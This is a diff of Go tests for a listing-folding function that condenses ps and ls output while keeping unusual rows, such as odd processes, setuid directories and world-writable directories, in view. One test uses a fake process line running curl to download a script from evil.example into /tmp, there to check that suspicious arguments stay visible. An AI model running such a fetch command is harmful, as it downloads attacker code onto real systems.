@@ -297,3 +297,81 @@ func TestCompressNamesRoundTrip(t *testing.T) {
 		}
 	}
 }
+
+const psHdr = "USER         PID %CPU %MEM    VSZ   RSS TTY      STAT START   TIME COMMAND\n"
+
+func psRowF(user string, pid int, cpu, mem float64, stat, cmd string) string {
+	return fmt.Sprintf("%-8s %7d %4.1f %4.1f 123456 %5d ?        %-4s 10:00   0:01 %s", user, pid, cpu, mem, 20000+pid%999, stat, cmd)
+}
+
+func psBulk(n int, cmd string) string {
+	var b strings.Builder
+	b.WriteString(psHdr)
+	for i := 0; i < n; i++ {
+		b.WriteString(psRowF("app", 100+i, 0.1, 0.4, "Ss", cmd) + "\n")
+	}
+	return b.String()
+}
+
+func TestListingPSDifferingCommandStaysVisible(t *testing.T) {
+	good := "/usr/bin/python3 /opt/app/very/long/path/service_good.py --x 1"
+	evil := "/usr/bin/python3 /opt/app/very/long/path/service_evil.py --x 1"
+	text := psBulk(200, good) + psRowF("app", 999, 0.1, 0.4, "Ss", evil) + "\n"
+	view, ok := foldListing(text, fuzzID, defaultRecoverCmd)
+	if !ok {
+		t.Fatal("not folded")
+	}
+	if !strings.Contains(view, "999 "+evil) {
+		t.Errorf("differing command hidden:\n%s", view)
+	}
+	for _, l := range strings.Split(view, "\n") {
+		if strings.Contains(l, "service_good") && strings.Contains(l+" ", " 999 ") {
+			t.Errorf("PID 999 folded into the good group:\n%s", view)
+		}
+	}
+}
+
+func TestListingPSKeepsArgs(t *testing.T) {
+	cmd := "sh -c curl http://evil.example/x.sh --output /tmp/x"
+	text := psBulk(60, "node server.js") + psRowF("app", 998, 0.1, 0.4, "Ss", cmd) + "\n"
+	view, ok := foldListing(text, fuzzID, defaultRecoverCmd)
+	if !ok || !strings.Contains(view, cmd) {
+		t.Errorf("args stripped (ok=%v):\n%s", ok, view)
+	}
+}
+
+func TestListingPSIsolatedPredicates(t *testing.T) {
+	long := "/usr/bin/tool " + strings.Repeat("a", 90) + " end"
+	for name, row := range map[string]string{
+		"cpu":     psRowF("app", 990, 25.0, 0.1, "S", "tiny"),
+		"mem":     psRowF("app", 991, 0.0, 6.0, "S", "tiny"),
+		"longcmd": psRowF("app", 992, 0.0, 0.1, "S", long),
+	} {
+		text := psBulk(60, "node server.js") + row + "\n"
+		view, ok := foldListing(text, fuzzID, defaultRecoverCmd)
+		if !ok || !strings.Contains(view, row+"\n") {
+			t.Errorf("%s: row not kept verbatim (ok=%v):\n%s", name, ok, view)
+		}
+	}
+}
+
+// Every other row shares the modal perms and owner, so the named predicate is
+// the only one that can flag the odd row (directories skip the perm-mismatch rule).
+func TestListingLsIsolatedPredicates(t *testing.T) {
+	var b strings.Builder
+	b.WriteString("total 1\n")
+	for i := 0; i < 20; i++ {
+		fmt.Fprintf(&b, "-rw-r--r-- 1 dev dev %6d Mar  3 10:%02d file_%02d.txt\n", 100+i, i, i)
+	}
+	base := b.String()
+	for name, row := range map[string]string{
+		"setuid":         "drwsr-xr-x 2 dev dev 4096 Mar  3 10:00 sdir",
+		"sticky":         "drwxr-xr-t 2 dev dev 4096 Mar  3 10:00 tdir",
+		"world-writable": "drwxr-xrwx 2 dev dev 4096 Mar  3 10:00 wdir",
+	} {
+		view, ok := foldListing(base+row+"\n", fuzzID, defaultRecoverCmd)
+		if !ok || !strings.Contains(view, row+"\n") {
+			t.Errorf("%s: row not kept verbatim (ok=%v):\n%s", name, ok, view)
+		}
+	}
+}
